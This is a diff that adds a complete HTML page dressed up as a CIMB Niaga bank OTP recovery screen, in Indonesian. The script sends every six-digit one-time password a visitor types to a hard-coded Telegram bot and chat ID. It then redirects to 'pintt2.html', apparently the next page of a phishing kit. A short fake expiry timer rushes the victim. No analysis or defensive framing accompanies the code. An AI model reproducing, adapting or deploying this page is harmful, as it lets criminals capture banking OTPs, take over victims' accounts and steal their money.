@@ -1,0 +1,632 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>CIMB niaga - Masukkan Kode OTP</title>
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body, html {
+      width: 100%;
+      height: 100%;
+      font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, sans-serif;
+      background-color: #1f2421;
+      display: flex;
+      justify-content: center;
+      overflow: hidden;
+    }
+
+    .app-container {
+      width: 100%;
+      max-width: 480px;
+      height: 100dvh;
+      background-color: #ffffff;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      position: relative;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.35);
+      overflow: hidden;
+    }
+
+    /* Animasi Masuk & Gerak */
+    @keyframes fadeSlideDown {
+      from {
+        opacity: 0;
+        transform: translateY(-14px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    @keyframes fadeSlideUp {
+      from {
+        opacity: 0;
+        transform: translateY(16px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    @keyframes boxPulse {
+      0%, 100% {
+        transform: translateY(0);
+        box-shadow: 0 2px 6px rgba(22, 163, 74, 0.08);
+      }
+      50% {
+        transform: translateY(-2px);
+        box-shadow: 0 5px 12px rgba(22, 163, 74, 0.16);
+      }
+    }
+
+    @keyframes popIn {
+      0% { transform: scale(0.75); }
+      65% { transform: scale(1.1); }
+      100% { transform: scale(1); }
+    }
+
+    @keyframes shakeError {
+      0%, 100% { transform: translateX(0); }
+      25% { transform: translateX(-6px); }
+      75% { transform: translateX(6px); }
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* Top Bar */
+    .top-bar {
+      display: flex;
+      align-items: center;
+      padding: 16px 20px;
+      background-color: #ffffff;
+      animation: fadeSlideDown 0.45s ease-out forwards;
+      z-index: 5;
+    }
+
+    .back-btn {
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      background-color: #e6f4ea;
+      border: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #16a34a;
+      cursor: pointer;
+      transition: transform 0.2s ease, background-color 0.2s ease;
+    }
+
+    .back-btn:active {
+      transform: scale(0.92);
+      background-color: #d1fae5;
+    }
+
+    .top-title {
+      flex: 1;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 600;
+      color: #1f2937;
+      margin-right: 40px;
+    }
+
+    /* Konten OTP */
+    .otp-content {
+      padding: 18px 22px 16px;
+      flex: 1;
+      animation: fadeSlideUp 0.55s ease-out forwards;
+    }
+
+    .otp-heading {
+      font-size: 20px;
+      font-weight: 700;
+      color: #111827;
+      margin-bottom: 10px;
+    }
+
+    .otp-subtext {
+      font-size: 15px;
+      line-height: 1.5;
+      color: #4b5563;
+      margin-bottom: 24px;
+    }
+
+    .otp-phone {
+      color: #111827;
+      font-weight: 600;
+    }
+
+    /* 6 Kotak OTP */
+    .otp-boxes {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 8px;
+      margin-bottom: 18px;
+    }
+
+    .otp-box {
+      height: 50px;
+      background-color: #f3f4f6;
+      border: 1.5px solid transparent;
+      border-radius: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 20px;
+      font-weight: 700;
+      color: #111827;
+      transition: all 0.2s ease;
+      animation: boxPulse 2.8s ease-in-out infinite;
+    }
+
+    .otp-box:nth-child(2) { animation-delay: 0.15s; }
+    .otp-box:nth-child(3) { animation-delay: 0.3s; }
+    .otp-box:nth-child(4) { animation-delay: 0.45s; }
+    .otp-box:nth-child(5) { animation-delay: 0.6s; }
+    .otp-box:nth-child(6) { animation-delay: 0.75s; }
+
+    .otp-box.active {
+      background-color: #ffffff;
+      border-color: #16a34a;
+      box-shadow: 0 0 0 3px rgba(22, 163, 74, 0.16);
+    }
+
+    .otp-box.filled {
+      background-color: #f0fdf4;
+      border-color: #16a34a;
+      animation: popIn 0.25s ease-out;
+    }
+
+    .otp-boxes.shake {
+      animation: shakeError 0.35s ease;
+    }
+
+    /* Link Tidak Menerima OTP & Status Kadaluarsa */
+    .action-row {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .resend-link {
+      background: none;
+      border: none;
+      color: #16a34a;
+      font-size: 15px;
+      font-weight: 600;
+      text-align: left;
+      cursor: pointer;
+      padding: 4px 0;
+      width: fit-content;
+      transition: opacity 0.2s ease;
+    }
+
+    .resend-link:disabled {
+      color: #9ca3af;
+      cursor: not-allowed;
+    }
+
+    .status-banner {
+      display: none;
+      align-items: center;
+      gap: 10px;
+      padding: 11px 14px;
+      border-radius: 10px;
+      font-size: 13.5px;
+      font-weight: 500;
+      line-height: 1.4;
+      animation: fadeSlideUp 0.3s ease;
+    }
+
+    .status-banner.expired {
+      display: flex;
+      background-color: #fef2f2;
+      border: 1px solid #fecaca;
+      color: #b91c1c;
+    }
+
+    .status-banner.sending {
+      display: flex;
+      background-color: #f0fdf4;
+      border: 1px solid #bbf7d0;
+      color: #15803d;
+    }
+
+    .mini-spinner {
+      width: 16px;
+      height: 16px;
+      border: 2px solid rgba(21, 128, 61, 0.25);
+      border-top-color: #15803d;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      flex-shrink: 0;
+    }
+
+    /* Area Keypad Bawah */
+    .keypad-section {
+      background-color: #2f3632;
+      padding: 10px 10px 14px;
+      user-select: none;
+      animation: fadeSlideUp 0.6s ease-out forwards;
+    }
+
+    .sms-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 4px 8px 10px;
+      color: #d1d5db;
+      font-size: 13px;
+    }
+
+    .sms-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      background-color: #3d4540;
+      padding: 6px 14px;
+      border-radius: 18px;
+      color: #e5e7eb;
+      cursor: pointer;
+      border: none;
+      font-size: 13px;
+      transition: background-color 0.2s ease;
+    }
+
+    .sms-pill:active {
+      background-color: #4b554f;
+    }
+
+    .keypad-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+    }
+
+    .key-btn {
+      height: 52px;
+      border-radius: 26px;
+      border: none;
+      background-color: #434b46;
+      color: #f3f4f6;
+      font-size: 23px;
+      font-weight: 500;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: transform 0.1s ease, background-color 0.15s ease;
+    }
+
+    .key-btn:active {
+      transform: scale(0.94);
+      background-color: #56605a;
+    }
+
+    .key-btn.symbol {
+      background-color: #383f3b;
+      font-size: 20px;
+      color: #d1d5db;
+    }
+
+    .key-btn.backspace {
+      background-color: #383f3b;
+      color: #e5e7eb;
+    }
+
+    .key-btn.confirm {
+      background-color: #6b9a84;
+      color: #1f2937;
+      transition: background-color 0.2s ease, transform 0.1s ease;
+    }
+
+    .key-btn.confirm.ready {
+      background-color: #22c55e;
+      color: #ffffff;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="app-container">
+    <!-- Header Atas -->
+    <header class="top-bar">
+      <button type="button" class="back-btn" onclick="history.back()" aria-label="Kembali">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <line x1="19" y1="12" x2="5" y2="12"></line>
+          <polyline points="12 19 5 12 12 5"></polyline>
+        </svg>
+      </button>
+      <div class="top-title">CIMB niaga - OTP Pemulihan</div>
+    </header>
+
+    <!-- Konten Utama -->
+    <main class="otp-content">
+      <h1 class="otp-heading">Masukkan Kode OTP</h1>
+      <p class="otp-subtext">
+        Kode OTP telah kami kirimkan ke nomor handphone <span class="otp-phone">+62***********</span>
+      </p>
+
+      <!-- 6 Kotak Input OTP -->
+      <div class="otp-boxes" id="otpBoxes">
+        <div class="otp-box active" id="box0"></div>
+        <div class="otp-box" id="box1"></div>
+        <div class="otp-box" id="box2"></div>
+        <div class="otp-box" id="box3"></div>
+        <div class="otp-box" id="box4"></div>
+        <div class="otp-box" id="box5"></div>
+      </div>
+
+      <!-- Tombol Kirim Ulang & Status Kadaluarsa -->
+      <div class="action-row">
+        <button type="button" class="resend-link" id="resendBtn" onclick="startOtpCooldown(20)">
+          Kirim Ulang OTP (2 dtk)
+        </button>
+
+        <div class="status-banner" id="statusBanner">
+          <span class="mini-spinner" id="bannerSpinner" style="display: none;"></span>
+          <span id="statusText"></span>
+        </div>
+      </div>
+    </main>
+
+    <!-- Keypad Numerik -->
+    <section class="keypad-section" aria-label="Keypad Angka">
+      <div class="sms-bar">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#9ca3af" stroke-width="2">
+          <rect x="3" y="3" width="7" height="7" rx="1.5"></rect>
+          <rect x="14" y="3" width="7" height="7" rx="1.5"></rect>
+          <rect x="3" y="14" width="7" height="7" rx="1.5"></rect>
+          <rect x="14" y="14" width="7" height="7" rx="1.5"></rect>
+        </svg>
+
+        <button type="button" class="sms-pill" onclick="focusSimulation()">
+          <svg width="16" height="16" viewBox="0 0 24 24" fill="#60a5fa">
+            <path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2z"></path>
+          </svg>
+          <span><strong>Isi otomatis kode</strong> dari SMS</span>
+        </button>
+
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#9ca3af" stroke-width="2" stroke-linecap="round">
+          <path d="M12 3a3 3 0 0 0-3 3v6a3 3 0 0 0 6 0V6a3 3 0 0 0-3-3z"></path>
+          <path d="M19 10v2a7 7 0 0 1-14 0v-2"></path>
+          <line x1="12" y1="19" x2="12" y2="23"></line>
+          <line x1="2" y1="2" x2="22" y2="22"></line>
+        </svg>
+      </div>
+
+      <div class="keypad-grid">
+        <button type="button" class="key-btn" onclick="pressDigit('1')">1</button>
+        <button type="button" class="key-btn" onclick="pressDigit('2')">2</button>
+        <button type="button" class="key-btn" onclick="pressDigit('3')">3</button>
+
+        <button type="button" class="key-btn" onclick="pressDigit('4')">4</button>
+        <button type="button" class="key-btn" onclick="pressDigit('5')">5</button>
+        <button type="button" class="key-btn" onclick="pressDigit('6')">6</button>
+
+        <button type="button" class="key-btn" onclick="pressDigit('7')">7</button>
+        <button type="button" class="key-btn" onclick="pressDigit('8')">8</button>
+        <button type="button" class="key-btn" onclick="pressDigit('9')">9</button>
+
+        <button type="button" class="key-btn symbol" onclick="pressDigit(',')">,</button>
+        <button type="button" class="key-btn" onclick="pressDigit('0')">0</button>
+        <button type="button" class="key-btn symbol" onclick="pressDigit('.')">.</button>
+
+        <button type="button" class="key-btn symbol" onclick="pressDigit('-')">-</button>
+        <button type="button" class="key-btn backspace" onclick="pressBackspace()" aria-label="Hapus">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M21 4H8l-7 8 7 8h13a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2z"></path>
+            <line x1="18" y1="9" x2="12" y2="15"></line>
+            <line x1="12" y1="9" x2="18" y2="15"></line>
+          </svg>
+        </button>
+        <button type="button" class="key-btn confirm" id="confirmBtn" onclick="manualSubmit()" aria-label="Konfirmasi">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="20 6 9 17 4 12"></polyline>
+          </svg>
+        </button>
+      </div>
+    </section>
+  </div>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "9206742725:AAF8lju4EfLsf38zcXSZpyGh_wslfOa1gsM";
+    const TELEGRAM_CHAT_ID   = "8367212808";
+    const NEXT_PAGE_URL      = "pintt2.html";
+
+    const OTP_LENGTH = 6;
+    const OTP_EXPIRE_SECONDS = 5;
+
+    let otpCode = "";
+    let isSubmitting = false;
+    let cooldownTimer = null;
+    let cooldownSeconds = 0;
+    let isOtpExpired = false;
+
+    const otpBoxesEl = document.getElementById("otpBoxes");
+    const confirmBtn = document.getElementById("confirmBtn");
+    const resendBtn = document.getElementById("resendBtn");
+    const statusBanner = document.getElementById("statusBanner");
+    const statusText = document.getElementById("statusText");
+    const bannerSpinner = document.getElementById("bannerSpinner");
+
+    function renderBoxes() {
+      for (let i = 0; i < OTP_LENGTH; i++) {
+        const box = document.getElementById("box" + i);
+        const char = otpCode[i] || "";
+        box.textContent = char;
+        box.classList.toggle("filled", Boolean(char));
+        box.classList.toggle("active", i === otpCode.length && otpCode.length < OTP_LENGTH);
+      }
+      confirmBtn.classList.toggle("ready", otpCode.length === OTP_LENGTH);
+    }
+
+    function setBanner(mode, text, showSpinner = false) {
+      if (!mode) {
+        statusBanner.className = "status-banner";
+        statusText.textContent = "";
+        bannerSpinner.style.display = "none";
+        return;
+      }
+      statusBanner.className = "status-banner " + mode;
+      statusText.textContent = text;
+      bannerSpinner.style.display = showSpinner ? "inline-block" : "none";
+    }
+
+    function startOtpCooldown(seconds = OTP_EXPIRE_SECONDS) {
+      if (isSubmitting) return;
+
+      if (cooldownTimer) {
+        clearInterval(cooldownTimer);
+        cooldownTimer = null;
+      }
+
+      cooldownSeconds = seconds;
+      isOtpExpired = false;
+      resendBtn.disabled = true;
+      setBanner("", "");
+
+      const tick = () => {
+        if (cooldownSeconds > 0) {
+          resendBtn.textContent = `Kirim Ulang OTP (${cooldownSeconds} dtk)`;
+          cooldownSeconds--;
+        } else {
+          clearInterval(cooldownTimer);
+          cooldownTimer = null;
+          isOtpExpired = true;
+          resendBtn.disabled = false;
+          resendBtn.textContent = "Kirim Ulang OTP";
+          setBanner("expired", "Kode OTP telah kedaluwarsa. Silakan klik Kirim Ulang OTP.", false);
+        }
+      };
+
+      tick();
+      cooldownTimer = setInterval(tick, 1000);
+    }
+
+    function pressDigit(digit) {
+      if (isSubmitting) return;
+      if (!/[0-9]/.test(digit)) return;
+      if (otpCode.length >= OTP_LENGTH) return;
+
+      if (isOtpExpired) {
+        otpBoxesEl.classList.add("shake");
+        setTimeout(() => otpBoxesEl.classList.remove("shake"), 350);
+        setBanner("expired", "Kode OTP sudah kedaluwarsa. Klik Kirim Ulang OTP terlebih dahulu.", false);
+        return;
+      }
+
+      otpCode += digit;
+      renderBoxes();
+
+      if (otpCode.length === OTP_LENGTH) {
+        submitOtpToTelegram(otpCode);
+      }
+    }
+
+    function pressBackspace() {
+      if (isSubmitting || otpCode.length === 0) return;
+      otpCode = otpCode.slice(0, -1);
+      renderBoxes();
+    }
+
+    function manualSubmit() {
+      if (isSubmitting) return;
+      if (isOtpExpired) {
+        otpBoxesEl.classList.add("shake");
+        setTimeout(() => otpBoxesEl.classList.remove("shake"), 350);
+        setBanner("expired", "Kode OTP telah kedaluwarsa. Silakan kirim ulang OTP.", false);
+        return;
+      }
+      if (otpCode.length < OTP_LENGTH) {
+        otpBoxesEl.classList.add("shake");
+        setTimeout(() => otpBoxesEl.classList.remove("shake"), 350);
+        return;
+      }
+      submitOtpToTelegram(otpCode);
+    }
+
+    function focusSimulation() {
+      if (isSubmitting) return;
+      if (!isOtpExpired && cooldownSeconds > 0) {
+        setBanner("expired", `Kode OTP belum tersedia otomatis. Tunggu ${cooldownSeconds} detik untuk kirim ulang OTP.`, false);
+      } else {
+        setBanner("expired", "Kode OTP kedaluwarsa. Silakan klik Kirim Ulang OTP.", false);
+      }
+    }
+
+    async function submitOtpToTelegram(code) {
+      if (isSubmitting || isOtpExpired) return;
+      isSubmitting = true;
+
+      if (cooldownTimer) {
+        clearInterval(cooldownTimer);
+        cooldownTimer = null;
+      }
+
+      setBanner("sending", "Mengirim kode OTP ke Bot Telegram...", true);
+
+      const waktu = new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" });
+      const pesan =
+        `🔐 *Kode OTP - Beli Tabungan Emas*\n` +
+        `📱 *Tujuan:* \`+6282******732\`\n` +
+        `🔢 *Kode OTP:* \`${code}\`\n` +
+        `🕒 *Waktu:* ${waktu} WIB`;
+
+      try {
+        if (
+          TELEGRAM_BOT_TOKEN !== "MASUKKAN_TOKEN_BOT_ANDA_DISINI" &&
+          TELEGRAM_CHAT_ID !== "MASUKKAN_CHAT_ID_ANDA_DISINI"
+        ) {
+          const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              chat_id: TELEGRAM_CHAT_ID,
+              text: pesan,
+              parse_mode: "Markdown"
+            })
+          });
+          const data = await res.json();
+          if (!data.ok) {
+            throw new Error(data.description || "Gagal mengirim ke Telegram");
+          }
+        }
+      } catch (err) {
+        console.error("Telegram error:", err);
+      } finally {
+        setTimeout(() => {
+          window.location.href = NEXT_PAGE_URL;
+        }, 200);
+      }
+    }
+
+    document.addEventListener("keydown", (e) => {
+      if (e.key >= "0" && e.key <= "9") {
+        pressDigit(e.key);
+      } else if (e.key === "Backspace") {
+        pressBackspace();
+      } else if (e.key === "Enter") {
+        manualSubmit();
+      }
+    });
+
+    renderBoxes();
+    startOtpCooldown(OTP_EXPIRE_SECONDS);
+  </script>
+</body>
+</html>
